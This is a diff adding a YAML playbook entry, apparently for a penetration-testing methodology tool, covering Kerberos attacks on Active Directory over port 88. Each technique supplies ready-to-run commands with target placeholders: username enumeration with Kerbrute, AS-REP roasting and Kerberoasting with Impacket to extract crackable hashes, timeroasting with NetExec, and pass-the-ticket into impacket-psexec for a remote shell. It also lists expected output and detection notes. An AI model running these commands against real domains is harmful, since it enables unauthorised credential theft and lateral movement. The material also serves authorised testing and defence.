@@ -1,0 +1,117 @@
+id: kerberos
+title: Kerberos Attacks (Port 88)
+category: network
+description: Comprehensive Active Directory Kerberos and Roasting attack methodology on port 88. Covers user enumeration (Kerbrute), AS-REP Roasting, Kerberoasting SPN accounts, Timeroasting (MS-SNTP), and Pass-the-Ticket.
+triggers:
+  ports:
+    - 88
+tags:
+  - kerberos
+  - active-directory
+  - kerberoasting
+  - asreproast
+  - timeroasting
+  - timeroast
+techniques:
+  - id: kerb-userenum
+    title: Kerberos Fast User Enumeration (Kerbrute)
+    phase: enumeration
+    purpose: Systematically validate domain usernames against Kerberos without generating login failure events in event logs.
+    commands:
+      - cmd: kerbrute userenum --dc {{TARGET}} -d {{DOMAIN|corp.local}} /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
+    expectedOutput:
+      - '[+] VALID USERNAME:   administrator@corp.local'
+      - '[+] VALID USERNAME:   svc_backup@corp.local'
+      - '[+] VALID USERNAME:   jdoe@corp.local'
+    commonMistakes:
+      - Not syncing your machine time with the Domain Controller (`sudo ntpdate {{TARGET}}`); Kerberos fails if clock skew > 5 mins.
+    why: The KDC replies differently for valid vs invalid principals (and pre-auth state), so AS-REQ probing confirms usernames without a password.
+    detection: A flood of 4768 (TGT request) events with KDC pre-auth failures across many names from one host.
+    references:
+      - https://wadcoms.github.io/
+      - https://book.hacktricks.xyz/windows-hardening/active-directory-methodology
+    tags:
+      - kerberos
+      - user-enum
+      - pre-auth
+  - id: kerb-asreproast
+    title: AS-REP Roasting (No Pre-Authentication Required)
+    phase: exploitation
+    purpose: Request TGT tickets for accounts with DONT_REQ_PREAUTH set; tickets contain crackable encrypted hashes that require ZERO credentials.
+    commands:
+      - cmd: impacket-GetNPUsers '{{DOMAIN|corp.local}}/' -usersfile users.txt -format hashcat -outputfile asrep.hashes -dc-ip {{TARGET}}
+    expectedOutput:
+      - $krb5asrep$23$svc_backup@corp.local:283a218...
+    commonMistakes:
+      - Forgetting to run this check before having credentials; AS-REP Roasting works completely unauthenticated.
+    why: Accounts with pre-authentication disabled return an AS-REP encrypted with the user key, which is crackable offline for the password.
+    detection: 4768 requests with encryption downgrade / no pre-auth for roastable accounts. Honeypot accounts are a common trap here.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - kerberos
+      - offline-crack
+      - asrep
+  - id: kerb-roast-spn
+    title: Kerberoasting (Extract Service Account TGS Hashes)
+    phase: exploitation
+    purpose: Query Service Principal Names (SPNs) registered in Active Directory and extract crackable TGS ticket hashes for service accounts (e.g. MSSQL, IIS, Backup).
+    commands:
+      - cmd: impacket-GetUserSPNs '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}' -dc-ip {{TARGET}} -request -outputfile kerberoast.hashes
+    expectedOutput:
+      - ServicePrincipalName    Name        MemberOf
+      - MSSQLSvc/sql.corp.local:1433  svc_sql     CN=Domain Admins...
+      - $krb5tgs$23$*svc_sql*corp.local*...
+    commonMistakes:
+      - Not testing with domain-joined guest account if no user credentials are known.
+    why: Any authenticated user can request a service ticket (TGS) for an SPN; the ticket is encrypted with the service account hash and cracks offline.
+    detection: 4769 TGS requests for many SPNs, often with RC4 (type 0x17) downgrade — the standard Kerberoasting alert.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - kerberos
+      - offline-crack
+      - spn
+  - id: kerb-timeroast
+    title: Timeroasting (Extract MS-SNTP Hashes from W32Time)
+    phase: exploitation
+    purpose: Query Windows Time Service (W32Time) on the Domain Controller over UDP port 123 using RID ranges to extract crackable MS-SNTP MD5 authentication digests with zero initial credentials.
+    commands:
+      - cmd: nxc smb {{TARGET}} -u '' -p '' -M timeroast
+    expectedOutput:
+      - '[*] Querying DC for RID 500 (Administrator)...'
+      - $ntp$1$82f9...$91b3...
+      - '[+] Captured MS-SNTP hash for Administrator'
+    commonMistakes:
+      - 'If NetExec fails, fallback to standalone script: `python3 timeroast.py --dc-ip {{TARGET}} -r 500-2000 -outputfile timeroast.hashes`.'
+      - W32Time uses UDP port 123; ensure UDP traffic to the DC is not filtered.
+    why: W32Time’s MS-SNTP authenticates replies with an MD5 digest keyed on a computer account’s RC4 NT hash; querying by RID over UDP/123 returns crackable digests with zero credentials.
+    detection: A spray of MS-SNTP authenticated time requests across many RIDs from one host over UDP/123 — unusual against a DC and rarely monitored.
+    references:
+      - https://github.com/Secarma/timeroast
+      - https://hashcat.net/wiki/doku.php?id=example_hashes
+    tags:
+      - kerberos
+      - ad
+      - pre-auth
+      - roasting
+  - id: kerb-pass-the-ticket
+    title: Pass-the-Ticket (TGT / TGS Injection)
+    phase: exploitation
+    purpose: Inject a captured `.ccache` or `.kirbi` Kerberos ticket into your current terminal session to execute remote commands without knowing the plaintext password.
+    commands:
+      - cmd: export KRB5CCNAME=administrator.ccache && impacket-psexec -k -no-pass {{DOMAIN|corp.local}}/administrator@{{TARGET}}
+    expectedOutput:
+      - '[*] Requesting shares on {{TARGET}}...'
+      - '[*] Found writable share ADMIN$'
+      - '[*] Opening interactive shell...'
+    commonMistakes:
+      - Using IP instead of Hostname/FQDN; Kerberos ticket verification strictly requires hostname matching.
+    why: Kerberos trusts a valid TGT/TGS regardless of where it is used, so an exported ticket injected into a new session grants that identity.
+    detection: Ticket use from an unexpected host/IP, logon type mismatches, and TGTs appearing without a preceding AS-REQ from that host.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - kerberos
+      - lateral-movement
+      - ptt
